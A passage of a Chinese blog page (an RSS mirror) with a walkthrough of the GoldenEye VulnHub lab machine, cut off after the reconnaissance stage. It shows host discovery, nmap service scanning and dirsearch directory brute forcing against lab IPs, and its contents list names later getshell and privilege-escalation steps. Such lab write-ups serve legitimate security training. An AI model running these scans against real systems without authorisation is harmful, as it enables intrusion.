@@ -1,0 +1,470 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+  <meta name="generator" content="Hexo 6.3.0">
+  <meta charset="utf-8">
+  
+
+  <meta http-equiv="x-dns-prefetch-control" content="on">
+  <link rel="dns-prefetch" href="https://fastly.jsdelivr.net">
+  <link rel="preconnect" href="https://fastly.jsdelivr.net" crossorigin>
+  <link rel="dns-prefetch" href="//unpkg.com">
+
+  <meta name="renderer" content="webkit">
+  <meta name="force-rendering" content="webkit">
+  <meta http-equiv="X-UA-Compatible" content="IE=Edge,chrome=1">
+  <meta name="HandheldFriendly" content="True">
+  <meta name="apple-mobile-web-app-capable" content="yes">
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+  <meta name="theme-color" content="#f8f8f8">
+  <title>GoldenEye 靶机通关记录 - RSSBOX</title>
+
+  
+    <meta name="description" content="这台是 VulnHub 上的老靶机，007 主题。打完之后回头整理笔记，发现整条线意外地完整：网页源码里的一句注释、POP3 邮箱、内部域名、CMS 后台、图片属性，最后靠内核漏洞拿到 root。中间卡了几次，把过程和坑记一下。 环境：  攻击机：Kali，192.168.157.133&#x2F;24 靶机：192.168.157.132&#x2F;24  先扫一遍 开始前先确认自己网段，用 netdiscove">
+<meta property="og:type" content="article">
+<meta property="og:title" content="GoldenEye 靶机通关记录">
+<meta property="og:url" content="https://rssbox.mhuig.top/rss/1c232251.html">
+<meta property="og:site_name" content="RSSBOX">
+<meta property="og:description" content="这台是 VulnHub 上的老靶机，007 主题。打完之后回头整理笔记，发现整条线意外地完整：网页源码里的一句注释、POP3 邮箱、内部域名、CMS 后台、图片属性，最后靠内核漏洞拿到 root。中间卡了几次，把过程和坑记一下。 环境：  攻击机：Kali，192.168.157.133&#x2F;24 靶机：192.168.157.132&#x2F;24  先扫一遍 开始前先确认自己网段，用 netdiscove">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/32405ad807dc422093085e34fd27ea7c~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=zCx7sq5brNNncNbp3LWh0q5h094%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/79dd396c7bd74231bdd17c2adeb4ce55~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=rqEhYFGJtaG2FmWSaZp44P213wE%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/2d3018e14fb949e0ac346899bb6c661c~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=f57X%2FkWOETNab5pdyHGSKut%2FVvM%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/193a652001e240e6babc5c3c75a754cb~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=ZIB55X9%2BYBbUNGx6J3Q09583upE%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/4589e914b5464bc3ba6ae79bbae1eaa9~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=PdajEicVxem2b2cUCY%2F06LtM7XI%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/262cfa0f2f2241919879c3fff0851f9a~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=RrqiKPdn28DcDbF9yH6SeR6qDJg%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/4ec241f55c89466f92a63a76765dbe48~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=Ui1MtL2AWjjgAArakU8DTtUTQ8o%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/c0f4d145e6bd49dba54c6fc0e85b7081~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=QpHaJENMAkoASYI7GnYE3EOvQzg%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/fc16495927954cdc9c72cd6afb80e96b~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=H65lkjWjYO43tovK%2B8eZY0kckrI%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/3027f6fdbc984b9e9bf4332118585a6c~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=5kW6jLkGk7tP%2BI2ZFL3QlsxmyMU%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/7dba2f33a1814feb8220943504c629a2~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=NGez1kemF8o9cASTAFWDFt5kjB4%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/8d6c514774ac445984847dfc38a432af~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=YtQxShS5Df3MHFglixh7Lea%2BBrQ%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/52b315c6aa884319b4709afa94314f0a~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=MMlFvOBJn5tdShG2SgUiXr3nuTU%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/6c5c3151829c45359a7f3ad6e92dec6f~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=6X9iuUkDqTfTWPvMFz02ovVDoj0%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/c25618dc03c942239b09a9d951716974~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=BbvezvxMKGiLdWKSWBtYBhCc6LY%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/004a6a2bbcbf4c8188b280fe31d36d6c~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=8QlQg%2ByyLooqgJEoNRLGmbH6BmU%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/fb0e79693e8a4ed69a175956ce0e3039~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=du%2B%2BnAv2u6jsucUNDkfD0aOpw6o%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/e3bc0eeb54e74f15b55a583c50772b52~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=dP%2FahQNwihykobWZkDUL%2F4eTSVQ%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/5987e7690c1748f0afd2d45287f3dad3~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=MPoat0UU3MT%2BNUsp1P1iVLBzet4%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/cd73b92ad2f4421eb582656db20cd690~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=seYTStrFW%2BuRoYnoVZ6Vnbzj8UQ%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/ae0a626c01b041dc8dab5c5f932925e3~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=M4Tk%2FAyakQX%2BbSTV4iMln0njNvo%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/dc4d712b13a44ab99a38b9972f2e1345~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=2lclzaQes9bIYtP1DglnbmidVWQ%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/bb690d3482294371b6cd9fee79aa333f~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=zi0Y8jFhMwWrBm9J6WNIh2N%2BfzE%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/e1f4db168c304b64a8f4146ce19f68bc~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=YyN%2Bw74XDWS9jygu75ekGa%2BhX9w%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/f30ca32f40b14c679628e9336b906c34~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=q2Vo2nff3%2F7GeG6zIyzHcBFHbXE%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/6a128d4469824afa9d2ed0d2d1cbe3ad~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=vCEdGJYwDVUT1OxbPPoAKiGkpOY%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/035cc875bd8941a9ad632c3ce2643990~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=lW%2BUJjJNSm%2BXlmzjiIdYApwYVeI%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/3427c8101a11411db6176727eb92a0c6~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=2RgH%2BWNQOmNnNadvGRVbok%2BWxxg%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/c0bb20aaedb54268a8df691bc111d60c~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=zx9am%2BCZcC1ZWwhKRuTOd3jaGFE%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/32260fbe58514d35ae2311972df6ad5d~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=B5yUF8Ha18rF6zH%2FSr6pEjs0j2o%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/2ed7baf7fae44f98acb20b0c050ede9b~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=ZsRY%2FYm2fQbFd8Y4iG4waQeww1g%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/b8ad92babaca4cad86d784218cfac282~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=ZuDzIx5FSLyLBmF8jcY8KDTQJkM%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/c02333c0771747dfa58935e2a4b7c9d3~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=XqU8B92qM3rDTOcf2KMhtdZgO80%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/f403de747d00477db7c68df1b7d00f6d~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=T1IpA07AGFRjuh8bKRX8t1pZ%2FZE%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/99bc8adcf22c48dd88abd150838a58ca~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=xUeu51TzEvRKjJzB71sLzV6B4d4%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/30010ab8f7db4b799d806f426da7bd47~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=1BfErJTNvk4JfWqU1uDRKmO3nX0%3D">
+<meta property="og:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/ac777961c46e4cbab8fbf31e0cee5b36~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=z4IFNnoyPeJIbchIkrC%2F9KE3llw%3D">
+<meta property="article:published_time" content="2026-12-04T11:03:12.000Z">
+<meta property="article:modified_time" content="2026-12-04T11:03:12.000Z">
+<meta property="article:author" content="MHuiG">
+<meta property="article:tag" content="媒体">
+<meta property="article:tag" content="掘金">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/32405ad807dc422093085e34fd27ea7c~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=zCx7sq5brNNncNbp3LWh0q5h094%3D">
+  
+  
+
+  <!-- feed -->
+  
+    <link rel="alternate" href="/atom.xml" title="RSSBOX" type="application/atom+xml">
+  
+
+  
+    
+<link rel="stylesheet" href="/css/main.css">
+
+  
+
+  
+
+  
+
+  
+
+
+  
+</head>
+
+<body>
+  
+
+
+
+
+  <div class="l_body" id="start">
+    <aside class="l_left" layout="post">
+    
+
+
+<header class="header">
+
+<div class="logo-wrap"><a class="avatar" target="_blank" rel="noopener" href="https://mhuig.top/"><div class="bg" style="opacity:0;background-image:url(https://static.mhuig.top/gh/cdn-x/placeholder@1.0.2/avatar/round/rainbow64@3x.webp);"></div><img no-lazy class="avatar" src="/avatar.png" onerror="javascript:this.classList.add('error');this.src='https://static.mhuig.top/gh/cdn-x/placeholder@1.0.1/image/2659360.svg';"></a><a class="title" href="/"><div class="main">RSSBOX</div><div class="sub normal cap">MHuiGのRSS订阅</div><div class="sub hover cap" style="opacity:0">rssbox.mhuig.top</div></a></div>
+<nav class="menu dis-select"><a class="nav-item active" href="/">RSS</a><a class="nav-item" target="_blank" rel="noopener" href="https://blog.mhuig.top/">博客</a><a class="nav-item" target="_blank" rel="noopener" href="https://mhuig.top/">关于</a></nav></header>
+
+<div class="widgets">
+
+<div class="widget-wrap single" id="toc"><div class="widget-header cap dis-select"><span class="name">本文目录</span></div><div class="widget-body fs14"><div class="doc-tree active"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">先扫一遍</span></a></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">密码藏在源码注释里</span></a></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">55007 端口：POP3 爆破</span></a></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">邮箱里翻出内部域名</span></a></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">Moodle 后台和图片属性</span></a></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">Getshell</span></a></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">提权</span></a></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">Flag</span></a></li><li class="toc-item toc-level-2"><a class="toc-link"><span class="toc-text">凭据速查</span></a></li></ol></div></div></div>
+
+
+</div>
+<footer class="footer dis-select"><div class="social-wrap"><a class="social" href="https://github.com/MHuiG" target="_blank" rel="external nofollow noopener noreferrer"><img class="lazy" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://static.mhuig.top/gh/cdn-x/placeholder@1.0.3/social/08a41b181ce68.svg"></a><a class="social" href="https://music.163.com/#/user/home?id=63035382" target="_blank" rel="external nofollow noopener noreferrer"><img class="lazy" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://static.mhuig.top/gh/cdn-x/placeholder@1.0.3/social/3845874.svg"></a><a class="social" href="/contact/" rel="noopener noreferrer"><img class="lazy" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://static.mhuig.top/gh/cdn-x/placeholder@1.0.3/social/a1b00e20f425d.svg"></a></div></footer>
+
+    </aside>
+    <div class="l_main">
+      
+
+      
+
+
+<div class="bread-nav fs12"><div id="breadcrumb"><a class="cap breadcrumb" href="/">主页</a><span class="sep"></span><a class="cap breadcrumb" href="/">文章</a><span class="sep"></span><a class="cap breadcrumb-link" href="/categories/%E5%AA%92%E4%BD%93/">媒体</a> <span class="sep"></span> <a class="cap breadcrumb-link" href="/categories/%E5%AA%92%E4%BD%93/%E6%8E%98%E9%87%91/">掘金</a></div><div id="post-meta">发布于&nbsp;<time datetime="2026-12-04T11:03:12.000Z">2026-12-04</time></div></div>
+
+<article class="content md post">
+<h1 class="article-title"><span>GoldenEye 靶机通关记录</span></h1>
+<div>
+<p>这台是 VulnHub 上的老靶机，007 主题。打完之后回头整理笔记，发现整条线意外地完整：网页源码里的一句注释、POP3 邮箱、内部域名、CMS 后台、图片属性，最后靠内核漏洞拿到 root。中间卡了几次，把过程和坑记一下。</p>
+<p>环境：</p>
+<ul>
+<li>攻击机：Kali，192.168.157.133/24</li>
+<li>靶机：192.168.157.132/24</li>
+</ul>
+<h2 data-id="heading-0">先扫一遍</h2>
+<p>开始前先确认自己网段，用 netdiscover 把同网段的机器扫出来：</p>
+<pre><code class="hljs language-bash" lang="bash">netdiscover -r 192.168.157.0/24
+<span class="hljs-comment"># 靶机：192.168.157.132</span>
+</code></pre>
+<p>拿到 IP 之后浏览器先访问一眼，同时 nmap 和 dirsearch 一起上：</p>
+<pre><code class="hljs language-bash" lang="bash">nmap -sV -sS 192.168.157.132
+dirsearch -u http://192.168.157.132 -e php,html,txt
+</code></pre>
+<p><img class="lazy" alt="nmap 端口结果" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/32405ad807dc422093085e34fd27ea7c~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=zCx7sq5brNNncNbp3LWh0q5h094%3D"></p>
+<p>端口是 25（smtp）、80（http）、55006 和 55007，后面两个一开始不知道是什么服务。</p>
+<p>访问 80 只给了一句提示，让去 /sev-home/ 登录：</p>
+<p><img class="lazy" alt="首页提示" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/79dd396c7bd74231bdd17c2adeb4ce55~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=rqEhYFGJtaG2FmWSaZp44P213wE%3D"></p>
+<p>dirsearch 扫出来基本都是 403，没啥直接能用的东西，所以重点又回到页面本身。</p>
+<p><img class="lazy" alt="dirsearch 结果" loading="lazy" referrerpolicy="no-referrer" src="data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAABGdBTUEAALGPC/xhBQAAADhlWElmTU0AKgAAAAgAAYdpAAQAAAABAAAAGgAAAAAAAqACAAQAAAABAAAAAaADAAQAAAABAAAAAQAAAADa6r/EAAAAC0lEQVQIHWNgAAIAAAUAAY27m/MAAAAASUVORK5CYII=" data-src="https://cors.mhuig.top/?r=https://juejin.cn&url=https://p3-xtjj-sign.byteimg.com/tos-cn-i-73owjymdk6/2d3018e14fb949e0ac346899bb6c661c~tplv-73owjymdk6-jj-mark-v1:0:0:0:0:5o6Y6YeR5oqA5pyv56S-5Yy6IEAg6ZmI56eL5pyI:q75.awebp?rk3s=f64ab15b&amp;x-expires=1797160048&amp;x-signature=f57X%2FkWOETNab5pdyHGSKut%2FVvM%3D"></p>
+<h2 data-id="heading-1">密码藏在源码注释里</h2>
+<p>进 /sev-home/ 是个登录框。页面看着平平无奇，按 F12 翻源码的时候直接挖到宝了：</p>
